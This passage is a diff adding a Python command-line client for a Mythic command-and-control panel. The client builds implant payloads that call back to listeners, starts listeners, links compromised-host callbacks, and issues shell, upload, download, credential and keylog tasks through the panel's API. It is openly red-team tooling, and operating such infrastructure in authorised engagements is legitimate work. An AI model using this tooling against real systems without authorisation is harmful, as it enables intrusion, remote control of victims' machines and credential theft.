@@ -1,0 +1,3392 @@
+#!/usr/bin/env python3
+"""mythic-cli — работа с экземпляром Mythic проекта через панель.
+
+Экземпляр у каждого проекта свой. Адрес панели и учётную запись инструмент читает из файла
+/etc/mythicctl/credentials (приоритет: флаг > переменная окружения > файл), в командах их
+передавать не нужно. Вывод — JSON-конверт {"ok", "action", "data", "error"}, код возврата 0/1.
+Маяки, задачи, файлы и артефакты обозначаются теми же номерами, что в панели. Списки показывают
+операцию, открытую учётной записи (operation list, operation use).
+
+  mythic-cli status                                     панель, учётная запись, операция, слушатели
+  mythic-cli profile list | params <профиль>            C2-профили и их параметры
+  mythic-cli profile file-list | file-read | file-write | file-remove        файлы в контейнере профиля
+  mythic-cli profile instance-list | instance-add | instance-import | instance-remove   наборы параметров
+  mythic-cli profile export <маяк> | import             конфигурация маяка для переноса
+  mythic-cli agent-type list | info <тип>               типы нагрузок: ОС, параметры сборки
+  mythic-cli command list <тип> | params <тип> <команда>
+  mythic-cli command loaded | load <маяк> <команда…> | unload <номер>
+  mythic-cli command disable-list | disable-add | disable-remove
+  mythic-cli listener list | start <профиль> | stop <профиль>
+  mythic-cli payload build --type <тип> [--os …] [--listener <порт>] [--command …] [--build K=V …] [--c2 K=V …]
+  mythic-cli payload list | show | download | rebuild | remove | export | extra
+  mythic-cli payload host-list | host-add | host-remove  где побывала нагрузка
+  mythic-cli payload wrapper-list                       типы-обёртки
+  mythic-cli callback list | show | graph | link | unlink | remove | edit | create
+  mythic-cli callback port-list | port-start | port-stop | port-check
+  mythic-cli task create <маяк> <команда> [текст…] [--arg K=V …] [--file <файл> …]
+  mythic-cli task list | output | artifact | comment | opsec-bypass | reissue | response-add
+  mythic-cli shell <маяк> "<команда>"
+  mythic-cli upload <маяк> <локальный файл> <путь на узле>
+  mythic-cli download <маяк> "<путь на узле>" [--output <куда>]
+  mythic-cli file list | download | upload | preview | update | tree | delete
+  mythic-cli artifact list | add | resolve <номер>
+  mythic-cli credential list | add | update | remove <номер>
+  mythic-cli keylog list
+  mythic-cli host add | remove                        файл на слушателе: узел скачивает сам
+  mythic-cli token api-list | api-create | api-remove  токены API
+  mythic-cli token list | remove                       маркеры доступа узлов
+  mythic-cli operation show | list | create | use | update | log-list | log-add | log-resolve | webhook-test
+  mythic-cli operator list | add | status | password | preferences | secrets | member-list | member-add | member-remove
+  mythic-cli tagtype list | add | remove | import      типы меток
+  mythic-cli tag list | add | remove                   метки
+  mythic-cli report generate | list | download         отчёты операции
+  mythic-cli attack list | task | add | remove         MITRE ATT&CK
+  mythic-cli browser container-list | script-list | script-add | script-update | script-remove | export
+  mythic-cli setting show | set                        настройки панели
+  mythic-cli eventing list | show | run | keyword | instance-list | instance-cancel | instance-retry
+                  | instance-run-again | step-retry | approval-list | approval-decide | update | export | verify | import
+  mythic-cli service list | test-log | test-webhook    сервисы-потребители
+  mythic-cli invite list | create | update             ссылки-приглашения
+  mythic-cli blocklist remove
+  mythic-cli translation list                           контейнеры трансляции
+"""
+
+from __future__ import annotations
+
+import argparse
+import base64
+import json
+import os
+import re
+import socket
+import ssl
+import sys
+import time
+import urllib.error
+import urllib.parse
+import urllib.request
+import uuid
+from collections.abc import Callable
+from typing import Any
+
+CREDENTIALS_ENV = "MYTHICCTL_CONFIG"
+CREDENTIALS_DEFAULTS = ("/etc/mythicctl/credentials", "~/.config/mythicctl/credentials")
+HTTP_TIMEOUT = 30.0
+POLL_INTERVAL = 2.0
+LISTENER_PROBE_TIMEOUT = 1.5
+# после этих фаз сборки ждать больше нечего
+BUILD_DONE = ("success", "error")
+# частые имена архитектуры и формата — к вариантам, которыми их называют типы нагрузок
+ALIASES = {
+    "amd64": "AMD_x64",
+    "x64": "AMD_x64",
+    "x86_64": "AMD_x64",
+    "arm64": "ARM_x64",
+    "exe": "WinExe",
+    "windows": "WinExe",
+    "service": "Service",
+    "shellcode": "Shellcode",
+    "source": "Source",
+}
+
+
+class ToolError(Exception):
+    """Ошибка операции: текст попадает в конверт и на экран."""
+
+
+# ---- панель ---------------------------------------------------------------------------------
+
+
+class Panel:
+    """Клиент панели Mythic: вход статической учётной записью, GraphQL, файлы."""
+
+    def __init__(self, base: str, username: str, password: str) -> None:
+        self.base = base.rstrip("/")
+        self.username, self.password = username, password
+        self.token = ""
+        # панель выпускает сертификат сама, доверенной подписи у него нет; к панели идём
+        # напрямую, минуя прокси окружения
+        context = ssl.create_default_context()
+        context.check_hostname = False
+        context.verify_mode = ssl.CERT_NONE
+        self.opener = urllib.request.build_opener(
+            urllib.request.ProxyHandler({}), urllib.request.HTTPSHandler(context=context)
+        )
+
+    @property
+    def host(self) -> str:
+        return self.base.split("://", 1)[1].rsplit(":", 1)[0]
+
+    def _call(self, method: str, path: str, body: bytes | None, headers: dict[str, str]) -> tuple[int, Any]:
+        request = urllib.request.Request(self.base + path, data=body, headers=headers, method=method)
+        try:
+            with self.opener.open(request, timeout=HTTP_TIMEOUT) as response:
+                payload = response.read()
+                if "json" in response.headers.get("Content-Type", ""):
+                    return response.status, json.loads(payload)
+                return response.status, payload
+        except urllib.error.HTTPError as error:
+            payload = error.read()[:2000]
+            try:
+                return error.code, json.loads(payload)
+            except ValueError:
+                return error.code, payload.decode("utf-8", "replace")
+        except (urllib.error.URLError, OSError, TimeoutError) as error:
+            raise ToolError(f"панель {self.base} недоступна: {error}") from error
+
+    def login(self) -> str:
+        if self.token:
+            return self.token
+        status, body = self._call(
+            "POST",
+            "/auth",
+            json.dumps({"username": self.username, "password": self.password}).encode(),
+            {"Content-Type": "application/json"},
+        )
+        if status != 200 or not isinstance(body, dict) or "access_token" not in body:
+            raise ToolError(f"вход в панель не удался: {status} {str(body)[:300]}")
+        self.token = str(body["access_token"])
+        return self.token
+
+    def _headers(self, content_type: str | None = "application/json") -> dict[str, str]:
+        token = self.login()
+        headers = {"Authorization": "Bearer " + token, "Cookie": "mythic=" + token}
+        if content_type:
+            headers["Content-Type"] = content_type
+        return headers
+
+    def gql(self, query: str, **variables: Any) -> Any:
+        """GraphQL-запрос: ошибки панели превращает в ToolError и возвращает data."""
+        _, body = self._call(
+            "POST",
+            "/v1/graphql",
+            json.dumps({"query": query, "variables": variables}).encode(),
+            self._headers(),
+        )
+        if not isinstance(body, dict):
+            raise ToolError(f"панель ответила не JSON: {str(body)[:300]}")
+        if body.get("errors"):
+            messages = "; ".join(str(item.get("message", item)) for item in body["errors"])
+            raise ToolError(f"панель отклонила запрос: {messages[:500]}")
+        return body.get("data")
+
+    def one(self, query: str, **variables: Any) -> dict[str, Any]:
+        """Единственная строка запроса; ToolError, если строки нет."""
+        data = self.gql(query, **variables)
+        rows = next(iter(data.values()))
+        if not rows:
+            raise ToolError("в панели нет объекта, указанного в команде: проверьте номер или идентификатор")
+        return rows[0]
+
+    def checked(self, query: str, **variables: Any) -> dict[str, Any]:
+        """Мутация: возвращает ответ и следит, что панель сообщила об успехе."""
+        answer = next(iter(self.gql(query, **variables).values()))
+        if not isinstance(answer, dict) or answer.get("status") != "success":
+            raise ToolError(f"панель не выполнила операцию: {str(answer)[:400]}")
+        return answer
+
+    def affected(self, query: str, **variables: Any) -> int:
+        """Мутация удаления или правки: число затронутых строк; ноль — объекта уже не было."""
+        answer = next(iter(self.gql(query, **variables).values()))
+        rows = int(answer["affected_rows"]) if isinstance(answer, dict) else 0
+        if rows == 0:
+            raise ToolError("в панели нет объекта, указанного в команде: проверьте номер или идентификатор")
+        return rows
+
+    def upload(self, path: str, *, delete_after_fetch: bool = False) -> str:
+        """Файл с диска — в хранилище панели; возвращает agent_file_id."""
+        if not os.path.isfile(path):
+            raise ToolError(f"файл не найден: {path}")
+        with open(path, "rb") as source:
+            content = source.read()
+        boundary = "mythiccli" + uuid.uuid4().hex
+        head = (
+            f"--{boundary}\r\n"
+            f'Content-Disposition: form-data; name="file"; filename="{os.path.basename(path)}"\r\n'
+            "Content-Type: application/octet-stream\r\n\r\n"
+        ).encode()
+        body = head + content + f"\r\n--{boundary}--\r\n".encode()
+        # адрес и поле те же, что у штатной библиотеки Mythic (register_file)
+        status, answer = self._call(
+            "POST",
+            "/api/v1.4/task_upload_file_webhook?auto_delete=false&delete_after_fetch="
+            + str(delete_after_fetch).lower(),
+            body,
+            self._headers(f"multipart/form-data; boundary={boundary}"),
+        )
+        if status != 200 or not isinstance(answer, dict) or not answer.get("agent_file_id"):
+            raise ToolError(f"выгрузка файла не удалась: {status} {str(answer)[:300]}")
+        return str(answer["agent_file_id"])
+
+    def download(self, file_id: str) -> bytes:
+        """Файл из хранилища панели по agent_file_id."""
+        for path in ("/direct/download/", "/api/v1.4/files/download/"):
+            status, answer = self._call("GET", path + urllib.parse.quote(file_id), None, self._headers(None))
+            if status == 200:
+                # отчёт в json приходит разобранным объектом — это тоже файл
+                return (
+                    answer if isinstance(answer, bytes) else json.dumps(answer, ensure_ascii=False).encode()
+                )
+        raise ToolError(f"загрузка файла не удалась: {status} {str(answer)[:300]}")
+
+    def profiles(self) -> list[dict[str, Any]]:
+        return self.gql(
+            "{ c2profile(order_by:{id:asc}) { id name description running container_running is_p2p semver } }"
+        )["c2profile"]
+
+    def profile(self, name: str) -> dict[str, Any]:
+        found = [profile for profile in self.profiles() if profile["name"] == name]
+        if not found:
+            raise ToolError(
+                f"C2-профиль «{name}» не установлен; есть: "
+                + ", ".join(profile["name"] for profile in self.profiles())
+            )
+        return found[0]
+
+    def profile_ports(self, name: str) -> list[int]:
+        """Порты, которые сервер профиля держит по своему config.json."""
+        data = self.gql(
+            "query($c:String!,$f:String!){ containerDownloadFile(container_name:$c, filename:$f)"
+            " { status error data } }",
+            c=name,
+            f="config.json",
+        )["containerDownloadFile"]
+        if data["status"] != "success" or not data.get("data"):
+            return []
+        # панель отдаёт base64 без выравнивания до кратного четырём
+        encoded = data["data"]
+        config = json.loads(base64.b64decode(encoded + "=" * (-len(encoded) % 4)))
+        return [
+            int(item.get("port") or item["bindaddress"].rsplit(":", 1)[1]) for item in config["instances"]
+        ]
+
+    def listeners(self) -> list[dict[str, Any]]:
+        """Слушатели экземпляра: профиль, его порты и состояние сервера профиля."""
+        return [
+            {
+                "profile": profile["name"],
+                "ports": self.profile_ports(profile["name"]),
+                "running": profile["running"],
+                "container_running": profile["container_running"],
+            }
+            for profile in self.profiles()
+        ]
+
+
+# ---- поля объектов --------------------------------------------------------------------------
+
+PAYLOAD_FIELDS = (
+    "id uuid description os build_phase build_message build_stderr build_stdout deleted"
+    " timestamp callback_alert callback_allowed payload_type_semver"
+    " filemetum { id agent_file_id filename_text } payloadtype { name }"
+    " c2profileparametersinstances { value instance_name c2profileparameter { name } }"
+)
+PAYLOAD_DETAIL_FIELDS = PAYLOAD_FIELDS + (
+    " buildparameterinstances { value buildparameter { name } } callbacks { display_id host user }"
+    " payloadcommands(order_by:{command_id:asc}) { command { cmd } }"
+)
+
+CALLBACK_FIELDS = (
+    "display_id id agent_callback_id user host ip external_ip pid process_name os architecture domain"
+    " integrity_level description active dead locked sleep_info last_checkin init_callback"
+    " timestamp payload { uuid payloadtype { name } } callbackc2profiles { c2profile { name } }"
+)
+EDGE_FIELDS = (
+    "id source_id destination_id metadata start_timestamp end_timestamp"
+    " source { display_id host } destination { display_id host } c2profile { name }"
+)
+
+TASK_FIELDS = (
+    "id display_id status completed command_name command_payload_type original_params"
+    " display_params comment timestamp opsec_pre_blocked opsec_pre_bypassed opsec_post_blocked"
+    " opsec_post_bypassed opsec_pre_message opsec_post_message parent_task_id"
+    " callback { display_id host user }"
+    " responses(order_by:{id:asc}) { response_text is_error }"
+    " filemeta { id agent_file_id filename_text full_remote_path_text is_screenshot }"
+    " taskartifacts { id artifact_text host resolved }"
+)
+
+
+def plain(value: Any) -> Any:
+    """Текстовое поле панели в виде текста: вывод задач, имена файлов и пути она хранит в base64."""
+    if not isinstance(value, str):
+        return value
+    packed = "".join(value.split())
+    if not packed:
+        return ""
+    try:
+        return base64.b64decode(packed + "=" * (-len(packed) % 4), validate=True).decode("utf-8")
+    except (ValueError, UnicodeDecodeError):
+        return value
+
+
+class Selection:
+    """Необязательные условия списочного запроса с их переменными.
+
+    Панель отвергает переменные, которых нет в запросе, и не прощает объявленных, но не переданных,
+    поэтому в запрос попадают только заданные условия.
+    """
+
+    def __init__(self) -> None:
+        self.conditions: dict[str, tuple[str, str, Any]] = {}
+
+    def add(self, key: str, kind: str, condition: str, value: Any) -> None:
+        if value is not None:
+            self.conditions[key] = (kind, condition, value)
+
+    def query(self, root: str, fields: str, limit: int) -> tuple[str, dict[str, Any]]:
+        """(текст запроса, переменные): список строк с этими условиями."""
+        parts = list(self.conditions.values())
+        where = ""
+        if len(parts) == 1:
+            where = ", where:" + parts[0][1]
+        elif parts:
+            where = ", where:{_and:[" + ",".join(part[1] for part in parts) + "]}"
+        declared = ", ".join(f"${key}:{kind}" for key, (kind, _, _) in self.conditions.items())
+        head = f"query({declared})" if declared else ""
+        text = f"{head}{{ {root}(order_by:{{id:desc}}, limit:{limit}{where}) {{ {fields} }} }}"
+        return text, {key: value for key, (_, _, value) in self.conditions.items()}
+
+
+def task_view(task: dict[str, Any]) -> dict[str, Any]:
+    """Задача так, как её видит оператор: состояние, вывод, файлы, артефакты."""
+    for item in task.get("filemeta") or []:
+        for key in ("filename_text", "full_remote_path_text"):
+            item[key] = plain(item.get(key))
+    responses = task.pop("responses", None) or []
+    task["output"] = "\n".join(str(plain(item["response_text"])) for item in responses)
+    task["output_is_error"] = any(item["is_error"] for item in responses)
+    task["files"] = task.pop("filemeta", None) or []
+    task["artifacts"] = task.pop("taskartifacts", None) or []
+    task["callback"] = (task.pop("callback") or {}).get("display_id")
+    return task
+
+
+def task_query(fields: str = TASK_FIELDS) -> str:
+    return f"query($t:Int!){{ task(where:{{display_id:{{_eq:$t}}}}) {{ {fields} }} }}"
+
+
+def callback_query(fields: str = CALLBACK_FIELDS) -> str:
+    return f"query($c:Int!){{ callback(where:{{display_id:{{_eq:$c}}}}) {{ {fields} }} }}"
+
+
+# ---- экземпляр и каталог --------------------------------------------------------------------
+
+
+def cmd_status(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    me, operation = my_operator(panel), current_operation(panel)
+    return {
+        "panel": panel.base,
+        "username": panel.username,
+        "callbackHost": args.callback_host or panel.host,
+        "listeners": panel.listeners(),
+        "operator": {"id": me["id"], "admin": me["admin"]},
+        "operation": {key: operation[key] for key in ("id", "name", "complete")},
+        "payloadTypes": panel.gql(
+            "{ payloadtype(order_by:{name:asc}) { name semver supported_os file_extension } }"
+        )["payloadtype"],
+    }
+
+
+def cmd_profile_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return {"profiles": panel.profiles()}
+
+
+def cmd_profile_params(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    panel.profile(args.name)
+    return {
+        "profile": args.name,
+        "parameters": panel.gql(
+            "query($n:String!){ c2profileparameters(where:{c2profile:{name:{_eq:$n}}},"
+            " order_by:{ui_position:asc}) { name description parameter_type required default_value"
+            " choices } }",
+            n=args.name,
+        )["c2profileparameters"],
+    }
+
+
+def cmd_agent_type_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return {
+        "types": panel.gql(
+            "{ payloadtype(order_by:{name:asc}) { name semver supported_os file_extension"
+            " wrapper supports_dynamic_loading } }"
+        )["payloadtype"]
+    }
+
+
+def cmd_agent_type_info(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return panel.one(
+        "query($n:String!){ payloadtype(where:{name:{_eq:$n}}) { name semver author note"
+        " supported_os file_extension wrapper supports_dynamic_loading"
+        " buildparameters(order_by:{ui_position:asc}) { name description parameter_type required"
+        " default_value choices supported_os }"
+        " payloadtypec2profiles { c2profile { name } } } }",
+        n=args.name,
+    )
+
+
+def cmd_command_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    commands = panel.gql(
+        "query($n:String!){ command(where:{payloadtype:{name:{_eq:$n}}}, order_by:{cmd:asc})"
+        " { cmd description version needs_admin supported_ui_features"
+        " commandparameters { name type required } } }",
+        n=args.type,
+    )["command"]
+    if not commands:
+        raise ToolError(f"неизвестный тип нагрузки «{args.type}»")
+    return {"type": args.type, "count": len(commands), "commands": commands}
+
+
+def cmd_command_params(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return panel.one(
+        "query($n:String!,$c:String!){ command(where:{payloadtype:{name:{_eq:$n}}, cmd:{_eq:$c}})"
+        " { cmd description help_cmd version needs_admin supported_ui_features attributes"
+        " commandparameters(order_by:{ui_position:asc}) { name display_name description type"
+        " required default_value choices cli_name supported_agents supported_agent_build_parameters"
+        " parameter_group_name } } }",
+        n=args.type,
+        c=args.command,
+    )
+
+
+# ---- слушатели ------------------------------------------------------------------------------
+
+
+def port_open(host: str, port: int) -> bool:
+    try:
+        with socket.create_connection((host, port), timeout=LISTENER_PROBE_TIMEOUT):
+            return True
+    except OSError:
+        return False
+
+
+def cmd_listener_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    listeners = panel.listeners()
+    host = args.callback_host or panel.host
+    if not args.no_check:
+        for listener in listeners:
+            listener["open"] = {str(port): port_open(host, port) for port in listener["ports"]}
+    return {
+        "callbackHost": host,
+        "pool": [int(item) for item in args.listener_ports.split(",") if item.strip()],
+        "listeners": listeners,
+    }
+
+
+def listener_switch(panel: Panel, name: str, action: str) -> dict[str, Any]:
+    profile = panel.profile(name)
+    answer = panel.checked(
+        "mutation($id:Int!,$a:String!){ startStopProfile(id:$id, action:$a) { status error } }",
+        id=int(profile["id"]),
+        a=action,
+    )
+    # сервер профиля перезапускается не мгновенно: состояние читаем после паузы
+    time.sleep(3)
+    return {"profile": name, "action": action, "answer": answer, **panel.profile(name)}
+
+
+def cmd_listener_start(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return listener_switch(panel, args.name, "start")
+
+
+def cmd_listener_stop(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return listener_switch(panel, args.name, "stop")
+
+
+def listener_for(panel: Panel, port: int | None) -> tuple[str, int]:
+    """C2-профиль и порт слушателя для нагрузки: указанный порт или первый http."""
+    table = [(listener["profile"], item) for listener in panel.listeners() for item in listener["ports"]]
+    if not table:
+        raise ToolError("у экземпляра нет слушателей: порты проекта не выданы")
+    if port is None:
+        prefer = [entry for entry in table if entry[0] == "http"] or table
+        return prefer[0][0], prefer[0][1]
+    found = [(profile, item) for profile, item in table if item == port]
+    if not found:
+        raise ToolError(
+            f"порт {port} не в пуле слушателей; доступно: "
+            + ", ".join(f"{profile}/{item}" for profile, item in table)
+        )
+    return found[0][0], port
+
+
+# ---- нагрузки -------------------------------------------------------------------------------
+
+
+def kv_items(pairs: list[str] | None, what: str) -> dict[str, str]:
+    values: dict[str, str] = {}
+    for pair in pairs or []:
+        key, separator, value = pair.partition("=")
+        if not separator or not key:
+            raise ToolError(f"{what} записан неверно: «{pair}» (нужно «ключ=значение»)")
+        values[key] = value
+    return values
+
+
+def choice_value(parameter: dict[str, Any], value: str) -> str:
+    """Вариант выбора по значению: точно, без учёта регистра или по частому имени."""
+    choices = [str(item) for item in parameter.get("choices") or []]
+    if value in choices:
+        return value
+    for candidate in (value.lower(), ALIASES.get(value.lower(), value)):
+        matched = [item for item in choices if item.lower() == candidate.lower()]
+        if matched:
+            return matched[0]
+    raise ToolError(
+        f"параметр сборки «{parameter['name']}» не принимает «{value}»; варианты: " + ", ".join(choices)
+    )
+
+
+def coerce(value: Any, kind: str, name: str) -> Any:
+    """Значение параметра в том виде, какого ждёт сборщик: массив — список, словарь — объект.
+
+    Пустая строка у массива или словаря ломает сборку: сборщик пытается разобрать её как JSON.
+    """
+    if not isinstance(value, str):
+        return value
+    if kind == "Array":
+        if not value.strip():
+            return []
+        try:
+            parsed = json.loads(value)
+        except ValueError:
+            parsed = [part.strip() for part in value.split(",") if part.strip()]
+        return parsed if isinstance(parsed, list) else [parsed]
+    if kind == "Dictionary":
+        if not value.strip():
+            return {}
+        parsed = json_value(value, name)
+        if not isinstance(parsed, dict):
+            raise ToolError(f"параметр «{name}» ждёт объект JSON")
+        return parsed
+    if kind == "Number":
+        try:
+            return int(value) if re.fullmatch(r"[-+]?\d+", value.strip()) else float(value)
+        except ValueError:
+            raise ToolError(f"параметр «{name}» ждёт число, получено «{value}»") from None
+    if kind == "Boolean":
+        if value.strip().lower() in {"true", "1", "yes"}:
+            return True
+        if value.strip().lower() in {"false", "0", "no"}:
+            return False
+        raise ToolError(f"параметр «{name}» ждёт true или false, получено «{value}»")
+    return value
+
+
+def json_value(text: str, name: str) -> Any:
+    try:
+        return json.loads(text)
+    except ValueError as error:
+        raise ToolError(f"параметр «{name}» ждёт JSON: {error}") from error
+
+
+def cmd_payload_build(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    info = panel.one(
+        "query($n:String!){ payloadtype(where:{name:{_eq:$n}}) { name supported_os file_extension"
+        " buildparameters { name parameter_type required default_value choices } } }",
+        n=args.type,
+    )
+    supported = [str(item) for item in info["supported_os"]]
+    if not supported:
+        raise ToolError(f"для нагрузки «{args.type}» не указаны поддерживаемые ОС")
+    if args.os:
+        matched = [item for item in supported if item.lower() == args.os.lower()]
+        if not matched:
+            raise ToolError(
+                f"нагрузка «{args.type}» не собирается под {args.os}; возможные ОС: " + ", ".join(supported)
+            )
+        selected = matched[0]
+    else:
+        selected = supported[0]
+    parameters = {item["name"]: item for item in info["buildparameters"]}
+    build = {name: item["default_value"] for name, item in parameters.items()}
+    overrides = kv_items(args.build, "параметр сборки")
+    for name, value in (("architecture", args.arch), ("output_type", args.format)):
+        if value is not None:
+            if name not in parameters:
+                raise ToolError(f"у нагрузки «{args.type}» нет параметра сборки «{name}»")
+            overrides[name] = choice_value(parameters[name], value)
+    for name in overrides:
+        if name not in parameters:
+            raise ToolError(
+                f"у нагрузки «{args.type}» нет параметров сборки: {name}; есть: "
+                + ", ".join(sorted(parameters))
+            )
+    build.update(overrides)
+    missing = [name for name, value in build.items() if value is None]
+    if missing:
+        raise ToolError(
+            "не заданы обязательные параметры сборки: " + "; ".join(f"--build {name}=…" for name in missing)
+        )
+    build = {name: coerce(value, parameters[name]["parameter_type"], name) for name, value in build.items()}
+
+    profile_name, port = listener_for(panel, args.listener)
+    host = args.callback_host or panel.host
+    scheme = "ws" if profile_name == "websocket" else "http"
+    c2_parameters = {
+        item["name"]: item
+        for item in panel.gql(
+            "query($n:String!){ c2profileparameters(where:{c2profile:{name:{_eq:$n}}})"
+            " { name default_value parameter_type } }",
+            n=profile_name,
+        )["c2profileparameters"]
+    }
+    c2 = {name: item["default_value"] for name, item in c2_parameters.items()}
+    # адрес обратного вызова — без порта: порт профиль проверяет отдельным параметром
+    c2["callback_host"] = f"{scheme}://{host}"
+    c2["callback_port"] = str(port)
+    given = kv_items(args.c2, "параметр профиля")
+    unknown = sorted(set(given) - set(c2_parameters))
+    if unknown:
+        raise ToolError(
+            f"у профиля «{profile_name}» нет параметров: {', '.join(unknown)}; есть: "
+            + ", ".join(sorted(c2_parameters))
+        )
+    c2.update(given)
+    c2 = {name: coerce(value, c2_parameters[name]["parameter_type"], name) for name, value in c2.items()}
+    definition = {
+        "description": args.description or f"mythic-cli {args.type} {selected}",
+        "payload_type": args.type,
+        "selected_os": selected,
+        "filename": args.filename or f"{args.type}_{selected.lower()}",
+        "build_parameters": [{"name": key, "value": value} for key, value in build.items()],
+        "c2_profiles": [{"c2_profile": profile_name, "c2_profile_parameters": c2}],
+    }
+    if args.command:
+        # тип нагрузки с подгрузкой команд собирается с перечисленными командами и своим ядром
+        definition["commands"] = args.command
+    if args.command_group:
+        definition["command_groups"] = args.command_group
+    answer = panel.checked(
+        "mutation($j:String!){ createPayload(payloadDefinition:$j) { status error uuid } }",
+        j=json.dumps(definition),
+    )
+    payload_uuid = str(answer["uuid"])
+    payload = panel.one(
+        f"query($u:String!){{ payload(where:{{uuid:{{_eq:$u}}}}) {{ {PAYLOAD_FIELDS} }} }}",
+        u=payload_uuid,
+    )
+    if not args.no_wait:
+        deadline = time.time() + args.timeout
+        while payload["build_phase"] not in BUILD_DONE and time.time() < deadline:
+            time.sleep(POLL_INTERVAL)
+            payload = panel.one(
+                f"query($u:String!){{ payload(where:{{uuid:{{_eq:$u}}}}) {{ {PAYLOAD_FIELDS} }} }}",
+                u=payload_uuid,
+            )
+    if payload["build_phase"] == "error":
+        detail = payload["build_message"] or payload["build_stderr"]
+        raise ToolError(f"сборка не удалась (нагрузка {payload_uuid}): {detail}")
+    data = {
+        "uuid": payload_uuid,
+        "type": args.type,
+        "os": payload["os"],
+        "listener": {"profile": profile_name, "port": port, "callbackHost": c2["callback_host"]},
+        "build": build,
+        "build_phase": payload["build_phase"],
+        "build_message": payload["build_message"],
+        "file": payload["filemetum"],
+    }
+    if payload["build_phase"] == "success" and args.output:
+        # панель хранит файл нагрузки под именем из определения с расширением типа
+        extension = (
+            info["file_extension"]
+            if str(info["file_extension"]).startswith(".")
+            else "." + str(info["file_extension"])
+        )
+        data["saved"] = save_file(
+            panel, payload["filemetum"], args.output, definition["filename"] + extension
+        )
+    return data
+
+
+def save_file(panel: Panel, filemeta: dict[str, Any] | None, output: str, name: str = "") -> str:
+    """Скачать файл из панели; имя берётся у файла (или заданное), если указан каталог."""
+    if not filemeta or not filemeta.get("agent_file_id"):
+        raise ToolError("у файла нет agent_file_id: он ещё не собран или уже удалён")
+    target = output
+    if os.path.isdir(output) or output.endswith(os.sep):
+        target = os.path.join(output, name or plain(filemeta["filename_text"]) or "file")
+    # сначала забираем файл, потом пишем: сбой загрузки не оставляет пустого файла
+    content = panel.download(str(filemeta["agent_file_id"]))
+    directory = os.path.dirname(os.path.abspath(target))
+    os.makedirs(directory, exist_ok=True)
+    with open(target, "wb") as sink:
+        sink.write(content)
+    os.chmod(target, 0o755)
+    return os.path.abspath(target)
+
+
+def cmd_payload_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    selection = Selection()
+    selection.add("t", "String", "{payloadtype:{name:{_eq:$t}}}", args.type)
+    query, variables = selection.query("payload", PAYLOAD_FIELDS, args.limit)
+    return {"payloads": panel.gql(query, **variables)["payload"]}
+
+
+def cmd_payload_show(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return panel.one(
+        f"query($u:String!){{ payload(where:{{uuid:{{_eq:$u}}}}) {{ {PAYLOAD_DETAIL_FIELDS} }} }}",
+        u=args.uuid,
+    )
+
+
+def cmd_payload_download(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    payload = panel.one(
+        f"query($u:String!){{ payload(where:{{uuid:{{_eq:$u}}}}) {{ {PAYLOAD_FIELDS} }} }}",
+        u=args.uuid,
+    )
+    return {
+        "uuid": payload["uuid"],
+        "build_phase": payload["build_phase"],
+        "file": payload["filemetum"],
+        "saved": save_file(panel, payload["filemetum"], args.output),
+    }
+
+
+def cmd_payload_rebuild(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return panel.checked(
+        "mutation($u:String!){ rebuild_payload(uuid:$u) { status error uuid } }", u=args.uuid
+    )
+
+
+def cmd_payload_remove(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return panel.checked(
+        "mutation($u:String!){ updatePayload(payload_uuid:$u, deleted:true) { status error id } }",
+        u=args.uuid,
+    )
+
+
+# ---- маяки ----------------------------------------------------------------------------------
+
+
+def cmd_callback_list(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    where = "" if args.all else ", where:{active:{_eq:true}}"
+    return {
+        "callbacks": panel.gql(
+            f"{{ callback(order_by:{{display_id:desc}}, limit:{args.limit}{where}) {{ {CALLBACK_FIELDS} }} }}"
+        )["callback"]
+    }
+
+
+def cmd_callback_show(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    callback = panel.one(callback_query(), c=args.id)
+    callback["outgoing"] = panel.gql(
+        "query($c:Int!){ callbackgraphedge(where:{source_id:{_eq:$c}}) {" + EDGE_FIELDS + "} }",
+        c=args.id,
+    )["callbackgraphedge"]
+    callback["incoming"] = panel.gql(
+        "query($c:Int!){ callbackgraphedge(where:{destination_id:{_eq:$c}}) {" + EDGE_FIELDS + "} }",
+        c=args.id,
+    )["callbackgraphedge"]
+    callback["tasks"] = panel.gql(
+        "query($c:Int!,$l:Int!){ task(where:{callback:{display_id:{_eq:$c}}}, order_by:{id:desc},"
+        " limit:$l) { display_id status completed command_name original_params timestamp } }",
+        c=args.id,
+        l=args.limit,
+    )["task"]
+    return callback
+
+
+def cmd_callback_graph(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return {
+        "edges": panel.gql("{ callbackgraphedge(order_by:{id:asc}) {" + EDGE_FIELDS + "} }")[
+            "callbackgraphedge"
+        ]
+    }
+
+
+def cmd_callback_link(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    panel.one(callback_query("display_id"), c=args.source)
+    panel.one(callback_query("display_id"), c=args.destination)
+    profile = panel.profile(args.profile or "http")
+    return panel.checked(
+        "mutation($s:Int!,$d:Int!,$p:String!){ callbackgraphedge_add(source_id:$s, destination_id:$d,"
+        " c2profile:$p) { status error } }",
+        s=args.source,
+        d=args.destination,
+        p=profile["name"],
+    )
+
+
+def cmd_callback_unlink(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    return panel.checked(
+        "mutation($e:Int!){ callbackgraphedge_remove(edge_id:$e) { status error } }", e=args.id
+    )
+
+
+def cmd_callback_remove(panel: Panel, args: argparse.Namespace) -> dict[str, Any]:
+    panel.one(callback_query("display_id"), c=args.id)
+    if args.delete:
+        return panel.checked(
+            "mutation($c:Int!){ deleteTasksAndCallbacks(callbacks:[$c]) { status error"
+            " failed_callbacks failed_tasks } }",
+            c=args.id,
